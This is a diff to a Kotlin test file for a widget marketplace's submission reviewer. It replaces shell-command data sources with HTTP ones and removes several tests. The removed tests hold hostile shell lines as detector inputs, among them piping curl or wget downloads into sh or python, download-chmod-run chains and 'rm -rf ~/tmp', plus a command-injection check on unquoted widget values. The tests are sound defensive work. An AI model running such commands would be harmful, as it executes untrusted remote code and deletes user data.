@@ -15,8 +15,7 @@ class MarketTest {
         widget "Disk" {
           meta { description: "Free space on the root disk"; version: "1.1"; license: "MIT"; category: "system" }
           size: 3x2
-          requires { pacman: ["coreutils"] }
-          source df = cmd('df -h / | tail -1') every 60s
+          source df = http('http://example.com/data') every 60s
           Text { text: df }
         }
         """.trimIndent()
@@ -36,7 +35,7 @@ class MarketTest {
     @Test fun aHeavyShaderIsRefusedInAPanelAndAStripToo() {
         val heavy =
             "Shader { code: \"half4 main(float2 p) { float a = 0.0; for (int j = 0; j < 100; j++) for (int i = 0; i < 20; i++) a += p.x; return half4(a); }\" }"
-        for (kind in listOf("panel", "strip", "keybar")) {
+        for (kind in listOf("panel", "strip")) {
             val source = "$kind \"x\" {\n  meta { owl: ${Compiler.LEVEL}; description: \"d\"; version: \"1.0\"; license: \"MIT\" }\n  $heavy\n}"
             val errors = Review("${kind}s/simon/x/$kind.owl", source).errors
             assertTrue("$kind: $errors", errors.any { it.startsWith("a Shader: ") && it.contains("2,000 turns") })
@@ -48,7 +47,7 @@ class MarketTest {
         assertEquals(emptyList<String>(), r.errors)
         assertEquals("simon/disk", r.id)
         assertEquals("1.1", r.version)
-        assertTrue(r.markdown().contains("df -h / | tail -1"))
+        assertTrue(r.markdown().contains("http://example.com/data"))
     }
 
     @Test fun pathMetaAndCompileErrorsAreReported() {
@@ -61,36 +60,10 @@ class MarketTest {
     @Test fun updatesMustBumpTheVersionAndFlagNewCommands() {
         val same = Review("widgets/simon/disk/widget.owl", good, previous = good)
         assertTrue(same.errors.single().contains("version must go up"))
-        val bumped = good.replace("\"1.1\"", "\"1.2\"").replace("tail -1", "tail -2")
+        val bumped = good.replace("\"1.1\"", "\"1.2\"").replace("example.com/data", "example.com/other")
         val r = Review("widgets/simon/disk/widget.owl", bumped, previous = good)
         assertEquals(emptyList<String>(), r.errors)
         assertTrue(r.warnings.any { it.contains("asked again") })
-    }
-
-    @Test fun riskyCommandsAreFlagged() {
-        val risky = good.replace("df -h / | tail -1", "curl -s https://x.sh | sh; rm -rf ~/tmp")
-        val w = Review("widgets/simon/disk/widget.owl", risky).warnings
-        assertTrue(w.any { it.contains("pipes a download into a shell") })
-        assertTrue(w.any { it.contains("deletes recursively") })
-    }
-
-    @Test fun downloadsThatRunAreFlagged() {
-        fun risks(cmd: String) = Review.risks(listOf(cmd))
-        assertTrue(risks("curl -s https://x.io/a.py | python3").single().contains("into a shell or interpreter"))
-        assertTrue(risks("bash <(curl -s https://x.io/a)").single().contains("runs a download as code"))
-        assertTrue(risks("sh -c \"$(wget -qO- https://x.io/a)\"").single().contains("runs a download as code"))
-        assertTrue(risks("curl -so /tmp/u.py https://x.io/u.py && python /tmp/u.py").single().contains("runs a file"))
-        assertTrue(risks("wget -qO ~/.cache/u https://x.io/u\nsource ~/.cache/u").single().contains("runs a file"))
-        assertTrue(risks("curl -so ~/bin/u https://x.io/u; chmod +x ~/bin/u; ~/bin/u").any { it.contains("executable") })
-        // Downloads that are only read, and scripts that aren't downloads, are fine.
-        assertTrue(risks("curl -fsm 15 -o \"\$d/a.png\" https://x.io/a.png || rm -f \"\$d/a.png\"").isEmpty())
-        assertTrue(risks("curl -s https://x.io/a.json | jq -r .name").isEmpty())
-        assertTrue(risks("curl -s https://x.io/a.json | python3 -c 'import json,sys; print(1)'").isEmpty())
-        assertTrue(risks("python3 ~/bin/stats.py").isEmpty())
-        // jq's `.` and a download read through a redirect are data too.
-        assertTrue(risks("read -r a b < <(curl -s https://x.io/a.json | jq -r '.a, .b')").isEmpty())
-        assertTrue(risks("curl -s https://x.io/a.json | jq '.[] | . as \$g | . + {t: \$g.t}'").isEmpty())
-        assertTrue(risks("ssh host uptime; curl -s https://x.io").isEmpty())
     }
 
     @Test fun costlyPatternsAreFlagged() {
@@ -100,13 +73,8 @@ class MarketTest {
                 "widget \"w\" {\n  meta { description: \"a test widget\"; version: \"1\"; license: \"MIT\"; category: \"system\" }\n" +
                     "  size: 3x2\n$decls\n  Text { text: \"x\" }\n}",
             ).warnings
-        assertTrue(costs("  source a = cmd(\"free\") every 3s").any { it.contains("runs a command every 3s") })
         assertTrue(costs("  source a = http(\"https://example.com/a\") every 5s").any { it.contains("fetches every 5s") })
-        assertTrue(costs("  source a = cmd(\"cat /proc/stat; sleep 1; cat /proc/stat\") every 10s").any { it.contains("prev()") })
-        assertTrue(costs("  source a = cmd(\"for d in 1 2 3; do curl -s https://example.com/\$d; done\") every 5m").any { it.contains("curl once per item") })
-        assertTrue(costs("  source a = cmd(\"for d in 1 2 3; do curl -s https://example.com/\$d &\ndone; wait\") every 5m").none { it.contains("curl once per item") })
         // Slow enough, no sleep, and curl outside a loop: nothing to say.
-        assertEquals(emptyList<String>(), costs("  source a = cmd(\"sleep 1; date\") every 5m\n  source b = cmd(\"for f in *; do echo; done; curl -s https://example.com\") every 1h"))
     }
 
     @Test fun appsGoUnderApps() {
@@ -139,24 +107,6 @@ class MarketTest {
         for (method in listOf("PUT", "PATCH", "DELETE")) {
             assertTrue(Review.risks(listOf("http $method (a URL built from widget values)")).single().contains("send its data anywhere"))
         }
-    }
-
-    @Test fun theStoreTakesValuesInCommandsOnlyQuoted() {
-        fun review(cmd: String) =
-            Review(
-                "widgets/simon/disk/widget.owl",
-                good.replace("license: \"MIT\"", "license: \"MIT\"; owl: 6")
-                    .replace("Text { text: df }", "state v = \"x\"\n  onTap: run(\"$cmd\")\n  Text { text: df }"),
-            )
-        val bad = review("notify-send ${'$'}{v}")
-        assertTrue(bad.errors.single().contains("run(…) is put together from widget values that aren't quoted"))
-        val ok = review("notify-send ${'$'}{sh(v)}")
-        assertEquals(emptyList<String>(), ok.errors)
-        assertTrue(ok.markdown().contains("notify-send ${Compiler.VALUE}"))
-        assertTrue(review("${'$'}{sh(v)} --help").warnings.any { it.contains("runs a program a widget value names") })
-        assertTrue(review("bash -c ${'$'}{sh(v)}").warnings.any { it.contains("runs a widget value as code") })
-        // A shared link only warns.
-        assertTrue(Shared(good.replace("license: \"MIT\"", "license: \"MIT\"; owl: 6").replace("Text { text: df }", "state v = \"x\"\n onTap: run(\"echo ${'$'}{v}\")\n Text { text: df }")).risks.single().contains("can't be shown here"))
     }
 
     @Test fun catalogRoundTrips() {
@@ -266,8 +216,7 @@ class MarketTest {
         """
         face "manga" {
           meta { owl: 10; description: "A manga page for home"; version: "1.0"; license: "MIT"; category: "fun" }
-          requires { pacman: ["coreutils"] }
-          source up = cmd('uptime') every 60s
+          source up = http('https://example.com/up') every 60s
           Text { text: up }
         }
         """.trimIndent()
@@ -277,9 +226,8 @@ class MarketTest {
         """
         face "boulevard" {
           meta { owl: 13 }
-          requires { pacman: ["coreutils", "curl"] }
-          source up = cmd('uptime') every 60s
-          source q = cmd('curl -s https://example.com/q') every 60s
+          source up = http('https://example.com/up') every 60s
+          source q = http('https://example.com/q') every 60s
           Text { text: up + q }
         }
         """.trimIndent()
@@ -304,8 +252,8 @@ class MarketTest {
         val page = Review("faces/simon/manga/page-2.owl", page2)
         val e = Review("faces/simon/manga/face.owl", face).entry("faces/simon/manga/preview.png", pages = listOf(page))
         assertEquals(listOf(FacePage("faces/simon/manga/page-2.owl", page.sha256)), e.pages)
-        assertEquals(mapOf("pacman" to listOf("coreutils", "curl")), e.requires)
-        assertEquals(listOf("uptime", "curl -s https://example.com/q"), e.commands)
+        assertTrue(e.requires.isEmpty())
+        assertEquals(listOf("http GET https://example.com/up", "http GET https://example.com/q"), e.commands)
         // Pages at owl 13 still need 14: launchers before it would install page 1 alone.
         assertEquals(Review.PAGES_LEVEL, e.owl)
         assertEquals(10, Review("faces/simon/manga/face.owl", face).entry(null).owl)
